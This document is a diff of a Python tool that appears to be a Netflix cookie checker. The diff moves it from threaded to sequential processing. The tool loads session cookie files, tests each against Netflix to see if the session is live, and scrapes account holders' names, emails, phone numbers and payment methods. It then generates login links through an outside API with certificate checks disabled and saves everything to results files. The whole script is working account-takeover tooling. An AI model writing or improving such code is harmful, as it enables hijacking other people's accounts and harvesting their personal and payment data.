@@ -20,7 +20,6 @@ import urllib.error
 import urllib.parse
 import time
 import threading
-from concurrent.futures import FIRST_COMPLETED, ThreadPoolExecutor, wait
 from contextlib import contextmanager
 from datetime import datetime
 from typing import Dict, Any, List, Tuple, Optional
@@ -37,39 +36,11 @@ except ImportError:
 # Optional requests support with warning suppression
 try:
     import requests
-    from requests.adapters import HTTPAdapter
     from urllib3.exceptions import InsecureRequestWarning
     warnings.simplefilter("ignore", InsecureRequestWarning)
     HAS_REQUESTS = True
 except ImportError:
     HAS_REQUESTS = False
-
-_thread_local = threading.local()
-
-
-def _get_netflix_session(pool_size: int = 32) -> "requests.Session":
-    s = getattr(_thread_local, "nf_session", None)
-    if s is None:
-        s = requests.Session()
-        adapter = HTTPAdapter(pool_connections=pool_size, pool_maxsize=pool_size)
-        s.mount("https://", adapter)
-        s.mount("http://", adapter)
-        s.headers.update(BROWSER_HEADERS)
-        _thread_local.nf_session = s
-    s.cookies.clear()
-    return s
-
-
-def _get_ftl_session(pool_size: int = 32) -> "requests.Session":
-    s = getattr(_thread_local, "ftl_session", None)
-    if s is None:
-        s = requests.Session()
-        adapter = HTTPAdapter(pool_connections=pool_size, pool_maxsize=pool_size)
-        s.mount("https://", adapter)
-        s.mount("http://", adapter)
-        s.verify = False
-        _thread_local.ftl_session = s
-    return s
 
 SCRIPT_DIR = os.path.dirname(os.path.abspath(__file__))
 RESULTS_DIR = os.path.join(SCRIPT_DIR, "results")
@@ -310,19 +281,12 @@ def step1_check_status(cookies: Dict[str, str], max_retries: int = 2) -> Tuple[b
 
     for attempt in range(1, max_retries + 1):
         if HAS_REQUESTS:
-            s = _get_netflix_session()
+            s = requests.Session()
+            s.headers.update(BROWSER_HEADERS)
             for k, v in cookies.items():
                 s.cookies.set(k, v, domain=".netflix.com")
             try:
-                r = s.get(account_url, allow_redirects=False, timeout=(4.0, 12.0))
-                hops = 0
-                while r.status_code in (301, 302, 303, 307, 308) and hops < 4:
-                    loc = r.headers.get("Location", "")
-                    if "login" in loc.lower():
-                        return False, f"DEAD (Redirected to login: {loc})", ""
-                    next_url = urllib.parse.urljoin(str(r.url), loc)
-                    r = s.get(next_url, allow_redirects=False, timeout=(4.0, 12.0))
-                    hops += 1
+                r = s.get(account_url, allow_redirects=True, timeout=15)
                 final_url = str(r.url).lower()
                 if "login" in final_url or r.status_code in (401, 403):
                     return False, f"DEAD (Redirected to login: {r.url})", ""
@@ -333,7 +297,7 @@ def step1_check_status(cookies: Dict[str, str], max_retries: int = 2) -> Tuple[b
                 err_str = str(e)
                 is_dns = "NameResolutionError" in err_str or "getaddrinfo failed" in err_str or "Errno 11001" in err_str
                 if attempt < max_retries:
-                    time.sleep(0.2)
+                    time.sleep(2)
                     continue
                 if is_dns:
                     return False, "DEAD (DNS/Network resolution failure for www.netflix.com - check internet/DNS)", ""
@@ -581,8 +545,7 @@ def step3_generate_links(cookies: Dict[str, str]) -> Tuple[Dict[str, str], str]:
     full_url = f"{FTL_API_URL}?{query_str}"
 
     if HAS_REQUESTS:
-        ftl_s = _get_ftl_session()
-        resp = ftl_s.get(full_url, headers=headers, timeout=(4.0, 15.0))
+        resp = requests.get(full_url, headers=headers, timeout=25, verify=False)
         resp.raise_for_status()
         data = resp.json()
     else:
@@ -760,6 +723,8 @@ def scan_cookies_with_loader() -> Tuple[List[str], str]:
     """Scan for cookie files with an independent dots12 loader (no box)."""
     with dots12_loader("Scanning cookies..."):
         cookie_files, scan_location = get_all_cookie_files()
+        if sys.stdout.isatty():
+            time.sleep(0.5)
 
     total = len(cookie_files)
     if total > 0:
@@ -774,52 +739,6 @@ def append_to_file(path: str, text: str) -> None:
     os.makedirs(os.path.dirname(path), exist_ok=True)
     with open(path, "a", encoding="utf-8") as f:
         f.write(text)
-
-
-def _process_cookie_worker(file_path: str) -> Dict[str, Any]:
-    """Read, check, extract info, and generate links for one cookie file."""
-    filename = os.path.basename(file_path)
-    timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
-
-    try:
-        cookies = read_cookie_file(file_path)
-    except Exception as e:
-        return {
-            "filename": filename,
-            "timestamp": timestamp,
-            "kind": "read_error",
-            "status_msg": f"DEAD (File read error: {e})",
-        }
-
-    is_active, status_msg, html_text = step1_check_status(cookies)
-    if not is_active:
-        return {
-            "filename": filename,
-            "timestamp": timestamp,
-            "kind": "dead",
-            "cookie_count": len(cookies),
-            "status_msg": status_msg,
-        }
-
-    data = step2_extract_info(html_text)
-    links: Optional[Dict[str, str]] = None
-    expiry_str = "Unknown"
-    link_err: Optional[str] = None
-    try:
-        links, expiry_str = step3_generate_links(cookies)
-    except Exception as e:
-        link_err = str(e)
-
-    return {
-        "filename": filename,
-        "timestamp": timestamp,
-        "kind": "active",
-        "status_msg": status_msg,
-        "data": data,
-        "links": links,
-        "expiry_str": expiry_str,
-        "link_err": link_err,
-    }
 
 
 def main():
@@ -855,162 +774,153 @@ def main():
 
     alive_count = 0
     dead_count = 0
-    inner_w = get_box_width() - 4
-    workers = min(32, max(1, total_files))
-    max_in_flight = workers * 4
-    idx = 0
 
-    with ThreadPoolExecutor(max_workers=workers) as executor:
-        path_iter = iter(cookie_files)
-        in_flight = set()
-        for _ in range(min(max_in_flight, total_files)):
-            in_flight.add(executor.submit(_process_cookie_worker, next(path_iter)))
+    for idx, file_path in enumerate(cookie_files, 1):
+        filename = os.path.basename(file_path)
+        timestamp = datetime.now().strftime("%Y-%m-%d %H:%M:%S")
+        inner_w = get_box_width() - 4
 
-        while in_flight:
-            done_futs, in_flight = wait(in_flight, return_when=FIRST_COMPLETED)
-            for fut in done_futs:
-                try:
-                    next_path = next(path_iter)
-                    in_flight.add(executor.submit(_process_cookie_worker, next_path))
-                except StopIteration:
-                    pass
+        try:
+            cookies = read_cookie_file(file_path)
+        except Exception as e:
+            err_msg = f"DEAD (File read error: {e})"
+            draw_box(
+                f"[{idx}/{total_files}] {filename} — DEAD",
+                [
+                    format_kv_line("Status", err_msg, inner_w, value_color=RED),
+                    format_kv_line("Checked At", timestamp, inner_w, value_color=DIM),
+                ],
+                border_color=RED,
+                title_color=BOLD + RED,
+            )
+            print()
+            append_to_file(DEAD_FILE, f"[{timestamp}] {filename} -> {err_msg}\n")
+            dead_count += 1
+            continue
 
-                idx += 1
-                res = fut.result()
-                filename = res["filename"]
-                timestamp = res["timestamp"]
-                kind = res["kind"]
+        # Step 1: Check Status (with deep-red dots12 loader)
+        with dots12_loader(f"[{idx}/{total_files}] Checking {truncate_plain(filename, 45)}..."):
+            is_active, status_msg, html_text = step1_check_status(cookies)
 
-                if kind == "read_error":
-                    err_msg = res["status_msg"]
-                    draw_box(
-                        f"[{idx}/{total_files}] {filename} — DEAD",
-                        [
-                            format_kv_line("Status", err_msg, inner_w, value_color=RED),
-                            format_kv_line("Checked At", timestamp, inner_w, value_color=DIM),
-                        ],
-                        border_color=RED,
-                        title_color=BOLD + RED,
-                    )
-                    print()
-                    append_to_file(DEAD_FILE, f"[{timestamp}] {filename} -> {err_msg}\n")
-                    dead_count += 1
-                    continue
+        if not is_active:
+            draw_box(
+                f"[{idx}/{total_files}] {filename} — DEAD",
+                [
+                    format_kv_line("Cookies", str(len(cookies)), inner_w, value_color=WHITE),
+                    format_kv_line("Status", status_msg, inner_w, value_color=NETFLIX_RED),
+                    format_kv_line("Checked At", timestamp, inner_w, value_color=DIM),
+                ],
+                border_color=DEEP_RED,
+                title_color=NETFLIX_RED,
+            )
+            print()
+            append_to_file(DEAD_FILE, f"[{timestamp}] {filename} -> {status_msg}\n")
+            dead_count += 1
+            continue
 
-                if kind == "dead":
-                    status_msg = res["status_msg"]
-                    draw_box(
-                        f"[{idx}/{total_files}] {filename} — DEAD",
-                        [
-                            format_kv_line("Cookies", str(res["cookie_count"]), inner_w, value_color=WHITE),
-                            format_kv_line("Status", status_msg, inner_w, value_color=NETFLIX_RED),
-                            format_kv_line("Checked At", timestamp, inner_w, value_color=DIM),
-                        ],
-                        border_color=DEEP_RED,
-                        title_color=NETFLIX_RED,
-                    )
-                    print()
-                    append_to_file(DEAD_FILE, f"[{timestamp}] {filename} -> {status_msg}\n")
-                    dead_count += 1
-                    continue
+        # Active session
+        alive_count += 1
 
-                # Active session
-                alive_count += 1
-                status_msg = res["status_msg"]
-                data = res["data"]
-                links = res["links"]
-                expiry_str = res["expiry_str"]
-                link_err = res["link_err"]
+        # Step 2 & 3: Extract Account Info & Generate Links (with deep-red dots12 loader)
+        with dots12_loader(f"[{idx}/{total_files}] Fetching account & links for {truncate_plain(filename, 38)}..."):
+            data = step2_extract_info(html_text)
+            links: Optional[Dict[str, str]] = None
+            expiry_str = "Unknown"
+            link_err: Optional[str] = None
+            try:
+                links, expiry_str = step3_generate_links(cookies)
+            except Exception as e:
+                link_err = str(e)
 
-                box_rows: List[str] = [
-                    format_kv_line("Status", f"ACTIVE — {status_msg}", inner_w, value_color=GREEN),
-                    format_kv_line("Holder", data["name"], inner_w, value_color=WHITE),
-                    format_kv_line("Email", data["email"], inner_w, value_color=WHITE),
-                    format_kv_line("Phone", data["phone"], inner_w, value_color=WHITE),
-                    format_kv_line("Country", data["country"], inner_w, value_color=WHITE),
-                    format_kv_line("Membership", data["membership_status"], inner_w, value_color=GREEN),
-                    format_kv_line("Plan", f"{data['plan_name']} ({data['quality']})", inner_w, value_color=YELLOW),
-                    format_kv_line("Billing", data["billing_date"], inner_w, value_color=WHITE),
-                ]
-                if data["payment_methods"]:
-                    box_rows.append(
-                        format_kv_line("Payment", ", ".join(data["payment_methods"]), inner_w, value_color=WHITE)
-                    )
-                box_rows.append(
-                    format_kv_line("Profiles", f"{len(data['profiles'])} detected", inner_w, value_color=WHITE)
-                )
+        box_rows: List[str] = [
+            format_kv_line("Status", f"ACTIVE — {status_msg}", inner_w, value_color=GREEN),
+            format_kv_line("Holder", data["name"], inner_w, value_color=WHITE),
+            format_kv_line("Email", data["email"], inner_w, value_color=WHITE),
+            format_kv_line("Phone", data["phone"], inner_w, value_color=WHITE),
+            format_kv_line("Country", data["country"], inner_w, value_color=WHITE),
+            format_kv_line("Membership", data["membership_status"], inner_w, value_color=GREEN),
+            format_kv_line("Plan", f"{data['plan_name']} ({data['quality']})", inner_w, value_color=YELLOW),
+            format_kv_line("Billing", data["billing_date"], inner_w, value_color=WHITE),
+        ]
+        if data["payment_methods"]:
+            box_rows.append(
+                format_kv_line("Payment", ", ".join(data["payment_methods"]), inner_w, value_color=WHITE)
+            )
+        box_rows.append(
+            format_kv_line("Profiles", f"{len(data['profiles'])} detected", inner_w, value_color=WHITE)
+        )
 
-                # Save to results/alive.txt
-                alive_entry = [
-                    "=" * 65,
-                    f"FILE:           {filename}",
-                    f"CHECKED AT:     {timestamp}",
-                    f"ACCOUNT HOLDER: {data['name']}",
-                    f"EMAIL:          {data['email']}",
-                    f"PHONE:          {data['phone']}",
-                    f"COUNTRY:        {data['country']}",
-                    f"STATUS:         {data['membership_status']}",
-                    f"PLAN:           {data['plan_name']} ({data['quality']} - {data['max_streams']})",
-                    f"NEXT BILLING:   {data['billing_date']}",
-                    f"PAYMENT:        {', '.join(data['payment_methods']) if data['payment_methods'] else 'N/A'}",
-                ]
-                if data['extra_members_max'] > 0:
-                    alive_entry.append(f"EXTRA MEMBERS:  {data['extra_members_used']} / {data['extra_members_max']}")
-                    for slot_idx, slot in enumerate(data['extra_slots'], 1):
-                        em = f" ({slot['email']})" if slot['email'] != 'N/A' else ''
-                        alive_entry.append(f"  Slot {slot_idx}: {slot['name']}{em} [{slot['state']}]")
+        # Save to results/alive.txt
+        alive_entry = [
+            "=" * 65,
+            f"FILE:           {filename}",
+            f"CHECKED AT:     {timestamp}",
+            f"ACCOUNT HOLDER: {data['name']}",
+            f"EMAIL:          {data['email']}",
+            f"PHONE:          {data['phone']}",
+            f"COUNTRY:        {data['country']}",
+            f"STATUS:         {data['membership_status']}",
+            f"PLAN:           {data['plan_name']} ({data['quality']} - {data['max_streams']})",
+            f"NEXT BILLING:   {data['billing_date']}",
+            f"PAYMENT:        {', '.join(data['payment_methods']) if data['payment_methods'] else 'N/A'}",
+        ]
+        if data['extra_members_max'] > 0:
+            alive_entry.append(f"EXTRA MEMBERS:  {data['extra_members_used']} / {data['extra_members_max']}")
+            for slot_idx, slot in enumerate(data['extra_slots'], 1):
+                em = f" ({slot['email']})" if slot['email'] != 'N/A' else ''
+                alive_entry.append(f"  Slot {slot_idx}: {slot['name']}{em} [{slot['state']}]")
 
-                if data['profiles']:
-                    alive_entry.append(f"PROFILES ({len(data['profiles'])}):")
-                    for p_idx, p in enumerate(data['profiles'], 1):
-                        badges = []
-                        if p["is_owner"]:
-                            badges.append("Owner")
-                        if p["is_kids"]:
-                            badges.append("Kids")
-                        if p["is_locked"]:
-                            badges.append("Locked")
-                        b_str = f" [{', '.join(badges)}]" if badges else ""
-                        alive_entry.append(f"  {p_idx}. {p['name']}{b_str}")
+        if data['profiles']:
+            alive_entry.append(f"PROFILES ({len(data['profiles'])}):")
+            for p_idx, p in enumerate(data['profiles'], 1):
+                badges = []
+                if p["is_owner"]:
+                    badges.append("Owner")
+                if p["is_kids"]:
+                    badges.append("Kids")
+                if p["is_locked"]:
+                    badges.append("Locked")
+                b_str = f" [{', '.join(badges)}]" if badges else ""
+                alive_entry.append(f"  {p_idx}. {p['name']}{b_str}")
 
-                alive_entry.append("=" * 65 + "\n\n")
-                append_to_file(ALIVE_FILE, "\n".join(alive_entry))
+        alive_entry.append("=" * 65 + "\n\n")
+        append_to_file(ALIVE_FILE, "\n".join(alive_entry))
 
-                # Step 3 results (single-line truncated in terminal UI; full in links.txt)
-                box_rows.append("---")
-                if links is not None:
-                    box_rows.append(format_kv_line("Token Expiry", expiry_str, inner_w, value_color=YELLOW))
-                    box_rows.append(format_kv_line("PC Link", links["PC / Browser"], inner_w, value_color=CYAN))
-                    box_rows.append(format_kv_line("Smart TV", links["Smart TV"], inner_w, value_color=CYAN))
-                    box_rows.append(format_kv_line("Mobile App", links["Mobile App"], inner_w, value_color=CYAN))
+        # Step 3 results (single-line truncated in terminal UI; full in links.txt)
+        box_rows.append("---")
+        if links is not None:
+            box_rows.append(format_kv_line("Token Expiry", expiry_str, inner_w, value_color=YELLOW))
+            box_rows.append(format_kv_line("PC Link", links["PC / Browser"], inner_w, value_color=CYAN))
+            box_rows.append(format_kv_line("Smart TV", links["Smart TV"], inner_w, value_color=CYAN))
+            box_rows.append(format_kv_line("Mobile App", links["Mobile App"], inner_w, value_color=CYAN))
 
-                    # Save full untruncated links to results/links.txt
-                    links_entry = [
-                        "=" * 65,
-                        f"FILE:         {filename}",
-                        f"EMAIL:        {data['email']} | PLAN: {data['plan_name']}",
-                        f"TOKEN EXPIRY: {expiry_str}",
-                        "-" * 65,
-                        f"PC / Browser: {links['PC / Browser']}",
-                        f"Smart TV:     {links['Smart TV']}",
-                        f"Mobile App:   {links['Mobile App']}",
-                        "=" * 65 + "\n\n",
-                    ]
-                    append_to_file(LINKS_FILE, "\n".join(links_entry))
-                else:
-                    box_rows.append(format_kv_line("Link Error", link_err or "Unknown error", inner_w, value_color=NETFLIX_RED))
-                    append_to_file(
-                        LINKS_FILE,
-                        f"[{timestamp}] {filename} ({data['email']}) -> Link Generation Error: {link_err}\n\n"
-                    )
+            # Save full untruncated links to results/links.txt
+            links_entry = [
+                "=" * 65,
+                f"FILE:         {filename}",
+                f"EMAIL:        {data['email']} | PLAN: {data['plan_name']}",
+                f"TOKEN EXPIRY: {expiry_str}",
+                "-" * 65,
+                f"PC / Browser: {links['PC / Browser']}",
+                f"Smart TV:     {links['Smart TV']}",
+                f"Mobile App:   {links['Mobile App']}",
+                "=" * 65 + "\n\n",
+            ]
+            append_to_file(LINKS_FILE, "\n".join(links_entry))
+        else:
+            box_rows.append(format_kv_line("Link Error", link_err or "Unknown error", inner_w, value_color=NETFLIX_RED))
+            append_to_file(
+                LINKS_FILE,
+                f"[{timestamp}] {filename} ({data['email']}) -> Link Generation Error: {link_err}\n\n"
+            )
 
-                draw_box(
-                    f"[{idx}/{total_files}] {filename} — ACTIVE",
-                    box_rows,
-                    border_color=GREEN,
-                    title_color=BOLD + GREEN,
-                )
-                print()
+        draw_box(
+            f"[{idx}/{total_files}] {filename} — ACTIVE",
+            box_rows,
+            border_color=GREEN,
+            title_color=BOLD + GREEN,
+        )
+        print()
 
     # Final Summary Box
     sum_w = get_box_width() - 4
